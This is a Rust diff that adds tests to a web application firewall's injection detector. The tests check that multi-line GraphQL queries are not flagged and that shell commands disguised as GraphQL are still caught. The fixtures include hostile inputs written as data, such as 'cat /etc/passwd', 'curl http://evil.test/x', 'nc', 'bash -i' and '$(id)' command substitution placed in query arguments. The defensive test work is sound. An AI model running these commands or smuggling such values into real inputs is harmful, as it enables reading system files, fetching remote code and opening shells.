@@ -370,3 +370,84 @@ fn a_bracket_does_not_hide_an_operator() {
         assert_eq!(post("text/plain", text.as_bytes()), Some(WafFindingKind::SyntacticNosqli), "{text}");
     }
 }
+
+/// Apollo and similar clients print a query over several lines, and nearly every one asks for `id`.
+#[test]
+fn a_graphql_document_with_a_field_on_each_line_holds_no_command() {
+    for document in [
+        "query P {\n  products {\n    id\n    name\n  }\n}",
+        "{\n  products {\n    id\n    name\n  }\n}",
+        "query P($first: Int = 24, $where: W = {status: \"new; or not\"}) {\r\n  products(first: $first, where: $where) {\r\n    id\r\n    name\r\n  }\r\n}\r\n",
+        "# The shop's products & more; see the wiki\nquery P @cached(ttl: 60) {\n  products {\n    # its key\n    id # is stable\n    name\n  }\n}",
+        "mutation M($input: UpdateInput!) {\n  update(input: $input) {\n    item {\n      name\n      id\n    }\n  }\n}",
+        "subscription S {\n  orders {\n    id\n  }\n}",
+        "query P {\n  node(id: \"a\\\"b\") {\n    ... on Product {\n      id\n    }\n  }\n}\n\nfragment F on Product {\n  id\n  name\n}",
+        "fragment F on Product {\n  id\n}\nquery P {\n  products {\n    ...F\n  }\n}",
+        // Cut off by the limit of the inspection.
+        "query P {\n  products {\n    id",
+    ] {
+        let body = serde_json::json!({ "query": document, "variables": { "first": 24 } }).to_string();
+        assert_eq!(post("application/json", body.as_bytes()), None, "{document}");
+        assert_eq!(post("application/graphql", document.as_bytes()), None, "{document}");
+        let encoded: String = document.bytes().map(|b| format!("%{b:02X}")).collect();
+        assert_eq!(query(&format!("query={encoded}")), None, "{document}");
+        let batch = format!("--b\r\nContent-Disposition: form-data; name=\"operations\"\r\n\r\n[{body}]\r\n--b--\r\n");
+        assert_eq!(post("multipart/form-data; boundary=b", batch.as_bytes()), None, "{document}");
+    }
+}
+
+#[test]
+fn a_long_list_of_fields_is_read_once() {
+    let document = format!("{{a{{{}", "\nid".repeat(20_000));
+    assert_eq!(post("application/graphql", document.as_bytes()), None);
+}
+
+/// Only `id` alone on a line of a selection is a field. Whoever dresses a command as GraphQL finds the
+/// rest of the shell as closed as before.
+#[test]
+fn a_command_dressed_as_graphql_is_still_found() {
+    for text in [
+        // No selection is open here.
+        "x\nid\n",
+        "query\nid\n",
+        "{\nid\n}",
+        "query P {\nid\n}",
+        "query P { a { b } }\nid\n",
+        "fragment F on P { a }\nid\n",
+        "query P(\nid\n) { a }",
+        "queryx P {\n a {\nid\n}}",
+        "x {\n a {\nid\n}}",
+        "} query P {\n a {\nid\n}}",
+        // What stands in front is no GraphQL.
+        "';query P {\n a {\nid\n}}",
+        "query P {\n a; b {\nid\n}}",
+        "query P {\n a | b {\nid\n}}",
+        "query P {\n a && b {\nid\n}}",
+        "query P {\n a -x {\nid\n}}",
+        "query P {\n a > /tmp/x {\nid\n}}",
+        "query P {\n a $x {\nid\n}}",
+        "query P {\n a 'b' {\nid\n}}",
+        "query P {\n a \"b\n {\nid\n}}",
+        // Other separators and arguments.
+        "query P {\n a {\n b;id\n}}",
+        "query P {\n a {\n b|id\n}}",
+        "query P {\n a {\nid;ls\n}}",
+        "query P {\n a {\nid|nc x\n}}",
+        "query P {\n a {\nid -u\n}}",
+        "query P {\n a {\nid > /tmp/x\n}}",
+        // Other commands.
+        "query P {\n a {\n id\n whoami\n}}",
+        "query P {\n a {\n id\n uname -a\n}}",
+        "query P {\n a {\n id\n cat /etc/passwd\n}}",
+        "query P {\n a {\n id\n curl http://evil.test/x\n}}",
+        "query P {\n a {\n id\n /bin/sh\n}}",
+        "query P {\n a {\n id\n bash -i\n}}",
+        "query P {\n a(b: \"$(id)\") {\n id\n}}",
+        "query P {\n a(b: \"`id`\") {\n id\n}}",
+        "query P {\n a {\n id\n}}\nid\n",
+        "query P {\n a {\n id\n}}; id",
+    ] {
+        assert_eq!(post("text/plain", text.as_bytes()), Some(WafFindingKind::SyntacticShell), "{text:?}");
+        assert_eq!(json_string(text), Some(WafFindingKind::SyntacticShell), "{text:?}");
+    }
+}
